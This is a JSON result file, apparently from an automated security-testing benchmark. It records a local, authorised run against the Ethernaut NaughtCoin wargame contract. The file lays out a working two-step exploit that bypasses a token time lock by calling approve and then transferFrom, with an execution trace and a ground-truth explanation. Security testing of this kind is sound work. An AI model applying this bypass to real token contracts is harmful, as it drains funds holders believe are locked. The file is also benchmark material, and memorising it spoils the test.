@@ -1,0 +1,143 @@
+{
+  "case": "ethernaut-naughtcoin",
+  "suite": "blind",
+  "description": "Ethernaut NaughtCoin: time-lock bypassed via inherited transferFrom",
+  "executed": true,
+  "detected": true,
+  "sequences_tried": 17,
+  "steps_executed": 43,
+  "elapsed_seconds": 0.8365,
+  "minimal_sequence": [
+    {
+      "index": 0,
+      "actor": "attacker",
+      "action": "approve_spender",
+      "params": {
+        "spender": "0xf39Fd6e51aad88F6F4ce6aB8827279cffFb92266",
+        "amount": 1000000000000000000000000
+      },
+      "target_contract": "ethernaut-naughtcoin",
+      "expected_effect": ""
+    },
+    {
+      "index": 1,
+      "actor": "attacker",
+      "action": "pull_via_transferFrom",
+      "params": {
+        "amount": 100000000000000000000000
+      },
+      "target_contract": "ethernaut-naughtcoin",
+      "expected_effect": ""
+    }
+  ],
+  "minimal_len": 2,
+  "observed": {
+    "player_balance": 900000000000000000000000,
+    "initial_supply": 1000000000000000000000000
+  },
+  "verdict": "INDEPENDENTLY_VERIFIED",
+  "independently_verified": true,
+  "control_reproduced": false,
+  "invariant_ids": [
+    "INV-LOCK"
+  ],
+  "trace": [
+    {
+      "index": 0,
+      "actor": "attacker",
+      "operation": "approve_spender",
+      "params": {
+        "spender": "0xf39Fd6e51aad88F6F4ce6aB8827279cffFb92266",
+        "amount": 1000000000000000000000000
+      },
+      "provenance": "executed",
+      "transport": "evm",
+      "status": "ok",
+      "accepted": true,
+      "http_status": null,
+      "error": "",
+      "latency_ms": 0.753,
+      "before": {
+        "player_balance": 1000000000000000000000000,
+        "initial_supply": 1000000000000000000000000
+      },
+      "after": {
+        "player_balance": 1000000000000000000000000,
+        "initial_supply": 1000000000000000000000000
+      },
+      "violated": [],
+      "response": {
+        "tx": "0x0a15b8e639e450856c578e3fb34855af9208e33d71e23094ae7900fdacc4b033",
+        "gasUsed": "0xb4d2"
+      }
+    },
+    {
+      "index": 1,
+      "actor": "attacker",
+      "operation": "pull_via_transferFrom",
+      "params": {
+        "amount": 100000000000000000000000
+      },
+      "provenance": "executed",
+      "transport": "evm",
+      "status": "ok",
+      "accepted": true,
+      "http_status": null,
+      "error": "",
+      "latency_ms": 0.734,
+      "before": {
+        "player_balance": 1000000000000000000000000,
+        "initial_supply": 1000000000000000000000000
+      },
+      "after": {
+        "player_balance": 900000000000000000000000,
+        "initial_supply": 1000000000000000000000000
+      },
+      "violated": [
+        "INV-LOCK"
+      ],
+      "response": {
+        "tx": "0x18be1a8cbf0a38c6f70705cd188486ecbaa37903b6d5c884037810914c17c575",
+        "gasUsed": "0xe7fe"
+      }
+    }
+  ],
+  "adapter": {
+    "name": "ethernaut-naughtcoin",
+    "transport": "evm",
+    "scope": {
+      "asset": "ethernaut-naughtcoin",
+      "authorized": true,
+      "reference": "local-evm:blackheart/statespace/runtime/evm (vendored DVDF v4.1.0 / OpenZeppelin Ethernaut)",
+      "allowed_hosts": [
+        "127.0.0.1",
+        "::1"
+      ],
+      "allowed_ports": [],
+      "allow_process_exec": false,
+      "notes": "ephemeral local anvil node; external bytecode; no network, no real funds",
+      "extra_evidence": []
+    },
+    "budget": {
+      "max_operations": 200000,
+      "max_seconds": 300.0,
+      "max_operations_per_run": 64,
+      "operations_used": 219,
+      "seconds_used": 0.9716
+    },
+    "timeout": 30.0,
+    "loaded": true,
+    "meta": {
+      "node": "http://127.0.0.1:36385",
+      "contracts": {
+        "coin": "0x8464135c8f25da09e49bc8782676a84730c318bc"
+      },
+      "snapshot_id": "0x0"
+    }
+  },
+  "errors": [],
+  "ground_truth": "Only `transfer` is time-locked; the inherited `transferFrom` is not, so the player approves a spender and the spender drains the locked balance.",
+  "target": "OpenZeppelin Ethernaut",
+  "repository": "https://github.com/OpenZeppelin/ethernaut",
+  "commit": "d05643a40aa98c45d66247c69ffceab8f44dd8cb"
+}
